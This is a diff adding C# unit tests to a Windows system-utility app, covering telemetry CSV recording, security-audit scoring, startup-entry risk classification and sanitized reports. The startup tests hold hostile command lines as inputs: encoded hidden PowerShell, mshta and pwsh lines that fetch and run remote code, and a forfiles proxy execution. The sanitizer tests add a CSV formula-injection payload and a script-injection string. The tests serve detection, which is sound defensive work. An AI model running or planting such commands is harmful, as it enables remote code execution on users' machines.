@@ -58,6 +58,28 @@ public sealed class WaveFeaturesTests
     }
 
     [Fact]
+    public void SparklineHelper_ComputeTrendIndicator_And_Snapshot_ClassifyRisingFallingStable()
+    {
+        var rising = SparklineHelper.SnapshotSamples(new[] { 10.0, 12.0, 11.0, 13.0, 22.0, 25.0, 28.0, 30.0 });
+        var (riseLabel, riseColor) = SparklineHelper.ComputeTrendIndicator(rising);
+        Assert.StartsWith("▲ +", riseLabel);
+        Assert.Equal("#F59E0B", riseColor);
+
+        var falling = SparklineHelper.SnapshotSamples(new[] { 60.0, 58.0, 55.0, 52.0, 32.0, 30.0, 25.0, 22.0 });
+        var (fallLabel, fallColor) = SparklineHelper.ComputeTrendIndicator(falling);
+        Assert.StartsWith("▼ -", fallLabel);
+        Assert.Equal("#22C55E", fallColor);
+
+        var stable = SparklineHelper.SnapshotSamples(new[] { 40.0, 41.0, 40.5, 40.8, 40.9, 41.1, 40.7, 41.0 });
+        var (stableLabel, stableColor) = SparklineHelper.ComputeTrendIndicator(stable);
+        Assert.Equal("▬ Stable", stableLabel);
+        Assert.Equal("#94A3B8", stableColor);
+
+        var (shortLabel, _) = SparklineHelper.ComputeTrendIndicator(new[] { 10.0, 20.0 });
+        Assert.Equal("▬ Stable", shortLabel);
+    }
+
+    [Fact]
     public void SettingsService_SavesLoadsAndClampsOutOfRangeValues()
     {
         string tempPath = Path.Combine(Path.GetTempPath(), $"pcman_test_settings_{Guid.NewGuid():N}.json");
@@ -222,5 +244,163 @@ public sealed class WaveFeaturesTests
         Assert.Contains(@"C:\Users\<USER>\secret.bin", md);
         Assert.Contains("[REDACTED-IP]", md);
         Assert.Contains("password=[REDACTED]", md);
+    }
+
+    [Fact]
+    public void TelemetryRecorderService_StartRecordStop_WritesInvariantCsvHeaderAndRows()
+    {
+        string tempDir = Path.Combine(Path.GetTempPath(), $"pcman_csv_test_{Guid.NewGuid():N}");
+        try
+        {
+            var recorder = new TelemetryRecorderService(tempDir);
+            Assert.False(recorder.IsRecording);
+
+            string csvPath = recorder.StartRecording();
+            Assert.True(recorder.IsRecording);
+            Assert.True(File.Exists(csvPath));
+
+            var snap = new HardwareSnapshot(
+                "Ryzen 5 4500U", 42.5, 61.2, 3400, 14.8, 1850,
+                "AMD Radeon", 18.4, 54.0, 512, 2048, 256, 8, 0,
+                7.25, 16.0, 45.3, 88);
+
+            recorder.RecordSample(snap, 92);
+            recorder.RecordSample(snap with { CpuTempCelsius = double.NaN, CpuLoadPercent = double.PositiveInfinity }, 150);
+
+            Assert.Equal(2, recorder.RecordedSamples);
+            string summary = recorder.StopRecording();
+            Assert.False(recorder.IsRecording);
+            Assert.Contains("Saved 2 telemetry samples", summary);
+
+            // Recording after Stop must be ignored
+            recorder.RecordSample(snap, 90);
+            Assert.Equal(2, recorder.RecordedSamples);
+
+            string[] lines = File.ReadAllLines(csvPath);
+            Assert.Equal(3, lines.Length);
+            Assert.StartsWith("Timestamp,CpuLoadPercent,CpuTempC,CpuClockMhz", lines[0]);
+            Assert.Contains(",42.5,61.2,3400,14.8,1850,18.4,54.0,512,7.25,16.00,45.3,92", lines[1]);
+            Assert.EndsWith(",0.0,0.0,3400,14.8,1850,18.4,54.0,512,7.25,16.00,45.3,100", lines[2]);
+        }
+        finally
+        {
+            if (Directory.Exists(tempDir)) Directory.Delete(tempDir, recursive: true);
+        }
+    }
+
+    [Fact]
+    public void SecurityAuditService_BuildReportFromSignals_ScoresEightDefenseChecksDeterministically()
+    {
+        var full = SecurityAuditService.BuildReportFromSignals(
+            uacEnabled: true,
+            firewallAllActive: true,
+            antivirusName: "Windows Defender",
+            pendingReboot: false,
+            smbV1Disabled: true,
+            defenderRealtimeEnabled: true,
+            secureBootEnabled: true,
+            rdpDisabled: true);
+
+        Assert.Equal(8, full.Checks.Count);
+        Assert.Equal(100, full.SecurityScore);
+        Assert.All(full.Checks, c => Assert.True(c.IsHealthy));
+
+        var hardenedHalf = SecurityAuditService.BuildReportFromSignals(
+            uacEnabled: true,
+            firewallAllActive: false,
+            antivirusName: "Windows Defender",
+            pendingReboot: true,
+            smbV1Disabled: true,
+            defenderRealtimeEnabled: false,
+            secureBootEnabled: true,
+            rdpDisabled: false);
+
+        Assert.Equal(8, hardenedHalf.Checks.Count);
+        Assert.Equal(50, hardenedHalf.SecurityScore);
+        Assert.Contains(hardenedHalf.Checks, c => c.Name == "Remote Desktop (RDP)" && !c.IsHealthy);
+        Assert.Contains(hardenedHalf.Checks, c => c.Name == "Defender Real-Time Shield" && !c.IsHealthy);
+    }
+
+    [Fact]
+    public void StartupService_EvaluateStartupRisk_ClassifiesLolbinsStagingAndSafeEntries()
+    {
+        var (psRisk, _) = StartupService.EvaluateStartupRisk("powershell.exe -NoP -w hidden -Enc SQBFAFgA");
+        Assert.Equal("High", psRisk);
+
+        var (lolRisk, _) = StartupService.EvaluateStartupRisk("mshta.exe https://example.com/payload.hta");
+        Assert.Equal("High", lolRisk);
+
+        var (tempRisk, _) = StartupService.EvaluateStartupRisk(@"C:\Users\Public\Temp\helper.exe");
+        Assert.Equal("Medium", tempRisk);
+
+        var (safeRisk, safeReason) = StartupService.EvaluateStartupRisk(@"""C:\Program Files\App\updater.exe"" --silent");
+        Assert.Equal("Low", safeRisk);
+        Assert.Equal("Standard startup item", safeReason);
+
+        var svc = new StartupService();
+        Assert.False(svc.RemoveStartupEntry(new StartupEntryItem("Escape", @"C:\Windows\System32\notepad.exe", "Startup Folder", true)));
+
+        var (pwshRisk, _) = StartupService.EvaluateStartupRisk("pwsh.exe -Command Invoke-Expression (irm https://example.com)");
+        Assert.Equal("High", pwshRisk);
+
+        var (forfilesRisk, _) = StartupService.EvaluateStartupRisk(@"forfiles /p c:\windows\system32 /m calc.exe /c notepad.exe");
+        Assert.Equal("High", forfilesRisk);
+
+        var (programDataRisk, _) = StartupService.EvaluateStartupRisk(@"C:\ProgramData\Updater\sync.exe");
+        Assert.Equal("Medium", programDataRisk);
+
+        Assert.Equal("'=CMD|'/C calc'!A0", TelemetryRecorderService.SanitizeCsvCell("=CMD|'/C calc'!A0"));
+    }
+
+    [Fact]
+    public void SecurityAudit10Checks_AndSanitizedHtmlJsonReports_ProtectPrivacyAndCredentials()
+    {
+        var full10 = SecurityAuditService.BuildReportFromSignals(
+            uacEnabled: true,
+            firewallAllActive: true,
+            antivirusName: "Windows Defender",
+            pendingReboot: false,
+            smbV1Disabled: true,
+            defenderRealtimeEnabled: true,
+            secureBootEnabled: true,
+            rdpDisabled: true,
+            lsaProtectionEnabled: true,
+            wdigestDisabled: true);
+        Assert.Equal(10, full10.Checks.Count);
+        Assert.Equal(100, full10.SecurityScore);
+
+        var weakLsa = SecurityAuditService.BuildReportFromSignals(
+            uacEnabled: true,
+            firewallAllActive: true,
+            antivirusName: "Windows Defender",
+            pendingReboot: false,
+            smbV1Disabled: true,
+            defenderRealtimeEnabled: true,
+            secureBootEnabled: true,
+            rdpDisabled: true,
+            lsaProtectionEnabled: false,
+            wdigestDisabled: false);
+        Assert.Equal(80, weakLsa.SecurityScore);
+        Assert.Contains(weakLsa.Checks, c => c.Name.Contains("RunAsPPL") && !c.IsHealthy);
+        Assert.Contains(weakLsa.Checks, c => c.Name.Contains("WDigest") && !c.IsHealthy);
+
+        var specs = new SystemSpecs(
+            "Windows 11 <script>203.0.113.55</script>", "10.0.26100", "64-bit",
+            @"C:\Users\abdelrahman\vendor", "ProBook", "1.0",
+            "Ryzen 5", "6/12", "16 GB", "Radeon",
+            Array.Empty<StorageDriveSpec>(), Array.Empty<NetworkAdapterSpec>());
+        var snap = new HardwareSnapshot("Ryzen 5 token=supersecret99", 10, 55, 3200, 12, 0, "Radeon 203.0.113.8", 5, 45, 512, 2048, 128, 8, 900, 8, 16, 50, 10);
+
+        string html = ProfileAndReportService.BuildDarkHtmlReport(specs, snap, 95);
+        Assert.DoesNotContain("<script>", html);
+        Assert.DoesNotContain("203.0.113.55", html);
+        Assert.DoesNotContain("abdelrahman", html);
+        Assert.DoesNotContain("supersecret99", html);
+
+        string jsonInv = ProfileAndReportService.BuildSanitizedJsonInventory(specs, snap);
+        Assert.DoesNotContain("203.0.113.8", jsonInv);
+        Assert.DoesNotContain("supersecret99", jsonInv);
+        Assert.DoesNotContain("abdelrahman", jsonInv);
+        Assert.Contains("[REDACTED-IP]", jsonInv);
     }
 }
